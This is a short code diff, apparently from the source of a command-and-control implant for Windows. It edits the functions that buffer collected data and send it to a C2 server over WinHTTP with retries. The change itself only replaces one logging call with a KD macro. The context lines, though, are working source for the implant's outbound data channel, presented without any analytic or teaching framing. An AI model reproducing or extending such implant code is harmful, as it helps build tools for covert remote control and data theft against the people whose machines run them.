@@ -190,7 +190,7 @@ void http_post_maybe(char * hook) {
 	if (http_post_len == 0)
 		return;
 
-	spawn_log("postflush len=", (long)http_post_len);
+	KD("postflush len=", (long)http_post_len);
 	_snprintf(myid, 128, "%d", bigsession.myid);
 	http_assemble_request(&myprofile, myuri, hook, SETTING_C2_POSTREQ,
 	                      myid, (int)strlen(myid), http_post_buffer, http_post_len, 1);
@@ -214,7 +214,7 @@ void http_post_maybe(char * hook) {
 		WinHttpCloseHandle(request);
 		Sleep(500);
 	}
-	spawn_log("postdone retry=", (long)retry);
+	KD("postdone retry=", (long)retry);
 	profile_free(&myprofile, http_post_len);
 	http_post_len = 0;
 	token_guard_stop();
@@ -238,7 +238,7 @@ void http_put(char * hook, void * buffer, int len, BOOL postNow) {
 	if ((len + (int)sizeof(unsigned int)) > post_max) {
 		if ((len + (int)sizeof(unsigned int)) > MAX_HTTP_POST)
 			return;
-		spawn_log("ch: over-cap item sent intact len=", (long)len);
+		KD("ch: over-cap item sent intact len=", (long)len);
 		http_post_maybe(hook);
 	}
 	else if ((http_post_len + len + (int)sizeof(unsigned int)) > post_max)
